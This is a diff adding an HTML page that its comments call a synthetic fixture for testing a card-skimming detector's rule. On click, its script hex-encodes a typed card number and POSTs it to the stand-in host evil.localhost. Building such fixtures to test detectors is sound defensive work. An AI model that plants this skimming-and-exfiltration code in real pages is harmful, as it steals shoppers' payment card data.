@@ -1,0 +1,30 @@
+<!doctype html>
+<!-- SYNTHETIC TEST FIXTURE — localhost only. Not a real skimmer. -->
+<!-- Purpose: exercise CardGuard rule B10 (T10). Technique: hex-encoded typed
+     PAN in a POST body. Blast radius: none. -->
+<html lang="en">
+  <head><meta charset="utf-8" /><title>T10 hex payload</title></head>
+  <body>
+    <label for="card">Card number</label>
+    <input id="card" autocomplete="cc-number" inputmode="numeric" maxlength="19" />
+    <button id="go" type="button">Run</button>
+    <script>
+      const params = new URLSearchParams(location.search);
+      window.__cgReady = true;
+      document.getElementById("go").addEventListener("click", () => {
+        const pan = params.get("pan") ?? document.getElementById("card").value;
+        const started = Date.now();
+        const hex = [...pan]
+          .map((character) => character.charCodeAt(0).toString(16).padStart(2, "0"))
+          .join("");
+        void fetch("http://evil.localhost:8080/t10", {
+          method: "POST",
+          mode: "no-cors",
+          body: hex,
+          headers: { "x-cardguard-channel": "t10" },
+        });
+        window.__cgSettled = { started };
+      });
+    </script>
+  </body>
+</html>
